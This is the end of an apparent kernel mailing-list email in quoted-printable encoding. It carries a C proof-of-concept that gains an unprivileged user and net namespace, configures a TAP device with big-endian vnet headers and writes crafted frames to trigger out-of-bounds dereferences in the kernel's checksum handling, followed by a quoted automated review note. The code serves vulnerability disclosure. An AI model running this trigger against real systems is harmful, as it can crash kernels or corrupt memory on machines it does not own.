-close(fd);
-return r < 0 ? -1 : 0;
-}
-
-
-static void become_unprivileged(void)
-{
-char buf[64];
-uid_t uid =3D 1000;
-gid_t gid =3D 1000;
-struct stat st;
-
-
-if (stat("/dev/net/tun", &st) =3D=3D 0) {
-printf("[*] /dev/net/tun mode %04o uid %u\n",
-     st.st_mode & 07777, st.st_uid);
-if ((st.st_mode & 0666) !=3D 0666 && geteuid() =3D=3D 0) {
-if (chmod("/dev/net/tun", 0666) =3D=3D 0)
-printf("[*] chmod 0666 /dev/net/tun (restores the "
-     "stock distro udev mode)\n");
-}
-}
-
-setgroups(0, NULL);
-if (setresgid(gid, gid, gid) || setresuid(uid, uid, uid)) {
-printf("[-] could not drop privileges: %s\n", strerror(errno));
-return;
-}
-/* setresuid() clears PR_SET_DUMPABLE, which makes /proc/self/* owned by
-* root and unwritable for us -- restore it before touching uid_map. */
-prctl(PR_SET_DUMPABLE, 1, 0, 0, 0);
-printf("[+] dropped to uid=3D%d gid=3D%d (no capabilities)\n",
-     getuid(), getgid());
-
-if (unshare(CLONE_NEWUSER | CLONE_NEWNET)) {
-printf("[-] unshare(CLONE_NEWUSER|CLONE_NEWNET): %s\n",
-     strerror(errno));
-return;
-}
-if (wr("/proc/self/setgroups", "deny"))
-printf("[-] setgroups: %s\n", strerror(errno));
-snprintf(buf, sizeof(buf), "0 %d 1", uid);
-if (wr("/proc/self/uid_map", buf))
-printf("[-] uid_map: %s\n", strerror(errno));
-snprintf(buf, sizeof(buf), "0 %d 1", gid);
-if (wr("/proc/self/gid_map", buf))
-printf("[-] gid_map: %s\n", strerror(errno));
-printf("[+] in new user+net namespace: uid-in-ns=3D%d (real uid outside "
-     "the ns is still %d)\n", geteuid(), uid);
-}
-
-int main(void)
-{
-static const unsigned int cand[] =3D {
-
-4032, 4040, 4096, 4160, 4352, 5000, 8000, 16000, 32000, 65273,
-};
-struct ifreq_ ifr;
-int fd, v, r;
-unsigned int i;
-
-setvbuf(stdout, NULL, _IONBF, 0);
-
-become_unprivileged();
-
-fd =3D open("/dev/net/tun", O_RDWR);
-if (fd < 0) {
-printf("[-] open /dev/net/tun: %s\n", strerror(errno));
-return 1;
-}
-
-memset(&ifr, 0, sizeof(ifr));
-strcpy(ifr.name, "tap0");
-ifr.flags =3D IFF_TAP_ | IFF_NO_PI_ | IFF_VNET_HDR_;
-if (ioctl(fd, TUNSETIFF, &ifr) < 0) {
-printf("[-] TUNSETIFF: %s\n", strerror(errno));
-return 1;
-}
-printf("[+] TUNSETIFF ok (%s, TAP|NO_PI|VNET_HDR) "
-     "-- ns_capable(net->user_ns, CAP_NET_ADMIN) over the owned netns\n",
-     ifr.name);
-
-v =3D VNET_HDR_SZ;
-if (ioctl(fd, TUNSETVNETHDRSZ, &v) < 0) {
-printf("[-] TUNSETVNETHDRSZ(%d): %s\n", v, strerror(errno));
-return 1;
-}
-printf("[+] TUNSETVNETHDRSZ=3D%d -> tunnel vnet hdr 'negotiated'\n", v);
-
-v =3D 0;
-ioctl(fd, TUNSETVNETLE, &v);
-v =3D 1;
-r =3D ioctl(fd, TUNSETVNETBE, &v);
-if (r < 0) {
-printf("[-] TUNSETVNETBE: %s\n", strerror(errno));
-printf("[-] this kernel is built WITHOUT CONFIG_TUN_VNET_CROSS_LE:\n"
-     "    tun_set_vnet_be() returns -EINVAL and\n"
-     "    tun_vnet_legacy_is_little_endian() is hard-wired to\n"
-     "    virtio_legacy_is_little_endian() =3D=3D true on x86, so the\n"
-     "    big-endian vnet-header path is compiled out.\n"
-     "    (A big-endian kernel -- s390x etc. -- takes it by default.)\n");
-return 1;
-}
-printf("[+] TUNSETVNETBE=3D1 -> hdr->csum_start is now read big-endian\n");
-printf("[*] csum_start bytes {0x%02x,0x%02x}: LE=3D%u (the value "
-     "skb_partial_csum_set() bounds), BE=3D%u (the value used as inner_th)\=
-n",
-     CSUM_START_B0, CSUM_START_B1, CSUM_START_LE, CSUM_START_BE);
-printf("[*] frame =3D %d bytes, linear area =3D 3712, skb->head =3D kmalloc=
--4k\n",
-     FRAME_LEN);
-
-for (i =3D 0; i < sizeof(cand) / sizeof(cand[0]); i++) {
-build(cand[i]);
-errno =3D 0;
-r =3D write(fd, pkt, sizeof(pkt));
-printf("[*] inner_nh=3D%-6u write=3D%d (%s)  -> dereference at "
-     "skb->data+%u =3D=3D skb->head+%u\n",
-     cand[i], r, r < 0 ? strerror(errno) : "accepted",
-     cand[i], cand[i] + 64);
-}
-
-printf("[*] done\n");
-return 0;
-}
-```
-
-
-
-> Please do not repost the series just to address the above. Instead,
-> reply to this email with the missing information, so that reviewers
-> can take it into account.
->
-> *IMPORTANT*: If you do repost (for other reasons) - please include
-> the relevant info in the cover letter or commit messages.
-> --
-> The evaluation is done by an LLM so it may be wrong, if you think
-> that is the case please reply and explain.
